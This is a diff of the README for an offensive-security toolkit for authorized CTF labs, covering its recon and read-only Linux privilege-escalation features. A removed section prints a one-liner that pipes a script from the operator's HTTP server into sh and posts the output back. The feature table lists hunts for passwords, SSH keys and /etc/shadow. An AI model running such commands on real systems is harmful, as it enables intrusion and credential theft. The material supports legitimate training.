@@ -6,13 +6,17 @@
 ![No dependencies](https://img.shields.io/badge/dependencies-none%20(stdlib%20only)-brightgreen)
 [![License: MIT](https://img.shields.io/badge/license-MIT-green)](https://github.com/Soulsagate/soul-toolkit/blob/main/LICENSE)
 
-A recon tool for **authorized** labs, CTFs and TryHackMe / Hack The Box boxes, built for people
-who are still learning what to do with a port list.
+Recon and Linux privilege escalation for **authorized** labs, CTFs and TryHackMe / Hack The Box
+boxes, built for people who are still learning what to do with the output.
 
-Tools like AutoRecon already scan broadly. `toolkit recon` scans, then **tells you exactly what
-to try next, ranked**, with a copy-paste command for each - and hands you output you can use
-straight away: a Markdown report, a self-contained HTML report, and a writeup skeleton for your
-notes vault.
+| Command | When | What you get |
+|---|---|---|
+| [`toolkit recon`](#what-you-get) | you have an IP | a staged scan, then the leads worth trying, ranked, with a command for each |
+| [`toolkit privesc`](#privilege-escalation) | you have a shell | a map of the routes from your user to root, ranked, with why each one works |
+
+Tools like AutoRecon and LinPEAS already collect everything. These two **tell you what to try
+next**, and hand you output you can use straight away: HTML and Markdown reports, and a head start
+on your writeup.
 
 > ⚠️ **Authorized use only.** Only point this at machines you own or have explicit
 > permission to test. Read [DISCLAIMER.md](https://github.com/Soulsagate/soul-toolkit/blob/main/DISCLAIMER.md).
@@ -20,7 +24,8 @@ notes vault.
 ```bash
 pipx install soul-toolkit
 toolkit doctor                           # what's installed, how to get the rest
-sudo "$(which toolkit)" recon 10.10.42.17
+sudo "$(which toolkit)" recon 10.10.42.17      # you have an IP
+toolkit privesc --ssh bob@10.10.42.17          # you have a login on a Linux box
 ```
 
 **New to this?** The step-by-step **[Getting started guide](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/getting-started.md)** walks you
@@ -34,7 +39,7 @@ reading the results, and fixes for the common errors.
 
 ## What you get
 
-Everything below is real output from one run against the deliberately vulnerable lab in
+This part is about `recon`; [`privesc` has its own section](#privilege-escalation). Everything below is real output from one run against the deliberately vulnerable lab in
 [`tests/lab/`](https://github.com/Soulsagate/soul-toolkit/tree/main/tests/lab) (anonymous FTP, a web app with an exposed `.git` and a hidden vhost,
 null-session SMB, a world-readable NFS export), run as root with the default profile:
 `toolkit recon 172.29.99.10 --writeup --room "Soul Lab"`.
@@ -207,10 +212,84 @@ Missing an optional tool only skips that check, with an install hint - `toolkit 
 you have. Want another service? [docs/writing-a-module.md](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/writing-a-module.md) walks through
 adding one.
 
+## Privilege escalation
+
+Once you have a shell on a Linux box, `privesc` looks at it with a **read-only** script and maps the
+routes from your user to root:
+
+![The privesc report: a map of routes from guest to root, with the picked route's details beside it](https://raw.githubusercontent.com/Soulsagate/soul-toolkit/main/docs/privesc-map.png)
+
+That's a real run against the [lab](https://github.com/Soulsagate/soul-toolkit/tree/main/tests/lab)'s second box. Sample report:
+[docs/sample-privesc.html](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/sample-privesc.html) (download and open it).
+
+The numbers are the order to try things in. Solid lines rest on something seen on the box; dashed
+ones need checking first. Pick a route to see why it works, what to do, **which machine to do it
+on**, and how to tell it worked. Mark what you tried, keep notes, then copy them out as a Markdown
+writeup draft. Marks and notes stay in your browser.
+
+### Getting the facts
+
+Pick whichever suits the box:
+
+```bash
+# You have an SSH login
+toolkit privesc --ssh bob@10.10.42.17
+
+# You have a reverse shell: this prints a one-liner to paste into it, then waits for the answer
+toolkit privesc --serve
+toolkit privesc --serve --wget      # no curl on the box
+
+# The box can't reach you: run the script there yourself and bring the output back
+toolkit privesc --script > collect.sh
+toolkit privesc --file collected.txt -n 10.10.42.17
+```
+
+An old box may refuse with `no matching host key type`. Add
+`--ssh-option HostKeyAlgorithms=+ssh-rsa`.
+
+### What it checks
+
+| Check | Looks for |
+|---|---|
+| sudo | what `sudo -l` allows, matched against [GTFOBins](https://gtfobins.github.io); programs with fixed arguments are told apart from ones you control; kept `LD_PRELOAD` |
+| SUID, SGID, capabilities | programs GTFOBins knows, ones that don't ship with the distribution, ones owned by another user, `cap_setuid` |
+| cron | scripts you can edit, missing scripts you can create (following cron's own `PATH`), `tar *` and friends in a folder you can write to |
+| files | writable `/etc/passwd`, sudoers or systemd units, readable `/etc/shadow` |
+| groups | docker, lxd, disk, shadow, adm |
+| passwords | shell history, configs, SSH keys, the login file a VPN config points to |
+| services | MySQL running as root, NFS exports with `no_root_squash` |
+| versions | PwnKit, Baron Samedit, Dirty Pipe, Dirty COW, old SUID exim: always "check first", because fixes are often added without changing the version |
+
+It says what it could *not* check, too, for example when `sudo -l` wants a password.
+
+**It doesn't exploit anything.** The script writes no files and changes no settings; it reads, prints
+and exits (`toolkit privesc --script` shows all of it). The box's logs will still show that you were
+there. LinPEAS checks far more: use it when this comes up empty.
+
+### Options
+
+```
+toolkit privesc (--serve | --ssh USER@HOST | --file FILE | --script) [options]
+
+  --ssh-option OPT        extra ssh -o option, repeatable
+  --port N                --serve: port to listen on (default 8000)
+  --ip ADDR               --serve: address to put in the one-liner (default: your VPN address)
+  --wget                  --serve: use wget instead of curl
+  --wait SEC              how long to wait for the results (default 600)
+  -n, --name NAME         results folder name (default: the target's IP)
+  -o, --output DIR        output directory (default: the config file's, else ./results)
+  -v, --verbose           show the commands being run
+  -q, --quiet             print only the ranked leads
+  --no-banner             don't print the S0UL banner
+```
+
+The results go into the same `results/<ip>/` folder as recon's: `privesc.html`, `privesc.md` and
+`privesc.json`.
+
 ## Install
 
 > First time? Follow the [Getting started guide](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/getting-started.md) instead - it covers the
-> same steps one at a time, per distro, plus [troubleshooting](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/getting-started.md#7-troubleshooting).
+> same steps one at a time, per distro, plus [troubleshooting](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/getting-started.md#8-troubleshooting).
 
 Requires **Python 3.9+** and **nmap**. Runs on any modern Linux: Kali, the TryHackMe AttackBox,
 Arch/EndeavourOS, Debian, Ubuntu, Linux Mint / LMDE. **WSL2** works too, as long as your VPN
@@ -248,8 +327,9 @@ On the TryHackMe AttackBox the tools below are already installed; clone and `pip
 
 ### 2. The tools it wraps
 
-The toolkit runs existing tools rather than reinventing them. Only nmap is required; a missing
-optional tool means that check is skipped with a warning and an install hint, never a crash.
+The toolkit runs existing tools rather than reinventing them. Only nmap is required, and only for
+`recon`; a missing optional
+tool means that check is skipped with a warning and an install hint, never a crash.
 
 | Tool | Needed for | Arch / EndeavourOS | Kali |
 |---|---|---|---|
@@ -261,6 +341,7 @@ optional tool means that check is skipped with a warning and an install hint, ne
 | `snmpwalk` | `snmp` checks | `sudo pacman -S net-snmp` | `sudo apt install snmp` |
 | `onesixtyone` | faster `snmp` community check (optional) | `yay -S onesixtyone` | `sudo apt install onesixtyone` |
 | `searchsploit` | `exploits` lookups | `yay -S exploitdb` | `sudo apt install exploitdb` |
+| `ssh` | `privesc --ssh` | `sudo pacman -S openssh` | `sudo apt install openssh-client` |
 | SecLists | better wordlists (optional) | `yay -S seclists` | `sudo apt install seclists` |
 
 **Debian / Ubuntu / Mint / LMDE:** everything above is in the normal repos *except* `exploitdb` and
@@ -295,7 +376,7 @@ sudo "$(which toolkit)" recon 10.10.42.17
 Results are handed back to your user (no root-owned files in your folders), and your own config
 file is used, not root's.
 
-## Usage
+## Recon usage
 
 ```
 toolkit recon TARGET [options]
@@ -347,7 +428,7 @@ Any flag you pass on top overrides the profile: `--profile quick --udp` is quick
 ### Config file
 
 Settings you'd pass every time (your wordlists, threads, where results go, a default profile) can
-live in `~/.config/soul-toolkit/config.ini`:
+live in `~/.config/soul-toolkit/config.ini`. `privesc` uses the `output` folder from it too:
 
 ```bash
 toolkit config --init   # writes a commented example
@@ -392,45 +473,6 @@ toolkit recon 10.10.42.17 -p 80 -m web \
   -w /usr/share/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt
 ```
 
-### Privilege escalation (`privesc`)
-
-Once you have a shell on a box, `privesc` runs a **read-only** collector on the target and ranks
-the most likely routes to root - the same "Where to start" idea as `recon`. It runs no exploits
-and changes nothing on the target (no files written, no packages installed); you can read the
-script first with `--script`.
-
-It checks: `sudo -l` rights (mapped to GTFOBins shell escapes), SUID/SGID binaries, file
-capabilities (`cap_setuid`...), cron jobs and writable cron scripts, writable systemd units,
-dangerous group membership (docker, lxd, disk, shadow, adm), writable critical files
-(`/etc/passwd`, `/etc/sudoers`), readable `/etc/shadow`, NFS `no_root_squash` exports, readable
-SSH keys and configs with passwords, and the sudo/kernel version (Baron Samedit, PwnKit, Dirty
-Pipe - flagged to confirm, never assumed).
-
-Three ways to collect, pick whichever suits the box:
-
-```bash
-# 1. Serve the collector over HTTP; paste the one-liner in your shell on the target
-toolkit privesc --serve
-#    -> prints:  curl -s http://10.9.1.5:8000/c | sh | curl -s --data-binary @- http://10.9.1.5:8000/r
-
-# 2. Collect over an existing SSH login
-toolkit privesc --ssh bob@10.10.42.17
-
-#    Old boxes that only offer an ssh-rsa host key:
-toolkit privesc --ssh user@10.10.42.17 --ssh-option HostKeyAlgorithms=+ssh-rsa
-
-# 3. Analyze collector output you captured yourself
-toolkit privesc --script > collect.sh     # read it, copy it to the target, run it, save the output
-toolkit privesc --file collect-out.txt
-```
-
-Open `results/<ip>/privesc.html` for the report: a map of every route from your user to root. Pick a
-route to see why it works, which machine to run the command on, and how to tell it worked. Mark what
-you tried and add notes, then copy them out as a Markdown writeup draft. Marks and notes stay in your
-browser. `privesc.md` and `privesc.json` hold the same results. It won't
-match LinPEAS for coverage - it's a cleaner, ranked front end for the checks that win most boxes,
-built into the toolkit you already use.
-
 ### Output
 
 **Where it goes:** every run creates `results/<target>/` - for example `results/10.10.42.17/` -
@@ -469,6 +511,9 @@ results/10.10.42.17/
 ├── report.html          # same report, one self-contained file: light/dark, collapsible, copy buttons
 ├── findings.json        # everything, machine-readable
 ├── writeup.md           # with --writeup: frontmatter, Recon filled in, empty Foothold/PrivEsc/Flags
+├── privesc.html         # from `toolkit privesc`: the map of routes to root
+├── privesc.md           # the same in Markdown
+├── privesc.json         # the same, machine-readable
 ├── nmap-ports.xml       # raw stage 1 output
 ├── nmap-services.xml    # raw stage 2 output
 ├── nmap-udp.xml         # raw UDP sweep (root only)
@@ -482,7 +527,9 @@ results/10.10.42.17/
 Obsidian callouts, so it drops straight into a notes vault or a writeups repo; it renders fine on
 GitHub too. An existing `writeup.md` is never overwritten - a timestamped copy is written instead.
 
-Reports replace your home directory with `~`, so they're safe to paste into writeups.
+Recon reports replace your home directory with `~`, so they're safe to paste into writeups. Privesc
+reports show the *target's* files and paths as they are; read one through before you share it if the
+box isn't a lab.
 `results/` is git-ignored so scan data never ends up in a commit.
 
 ## Development
@@ -498,20 +545,17 @@ touching real targets; tests that need a real tool skip when it isn't installed.
 on Python 3.9-3.14.
 
 - [CONTRIBUTING.md](https://github.com/Soulsagate/soul-toolkit/blob/main/CONTRIBUTING.md) - ground rules and workflow
-- [docs/writing-a-module.md](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/writing-a-module.md) - add a service module, step by step
+- [docs/writing-a-module.md](https://github.com/Soulsagate/soul-toolkit/blob/main/docs/writing-a-module.md) - add a recon service module, step by step
 - [CHANGELOG.md](https://github.com/Soulsagate/soul-toolkit/blob/main/CHANGELOG.md) - what changed in each version
 
 ## Roadmap
 
-`recon` and `privesc` are built. Planned next, roughly in order:
+Done: `recon` and `privesc`. Planned next, roughly in order:
 
 - `scan` - raw-socket port scanner
 - `report` - log commands and screenshots during a box, export an engagement report
 - `web` - deeper web checks (headers, CMS-specific enumeration)
 - `hash`, `wordlist`, `shell`, `loot`, `vpn`
-
-Done: `recon` (staged nmap + service modules + report), `privesc` (ranked Linux
-privilege-escalation enumeration).
 
 ## License
 
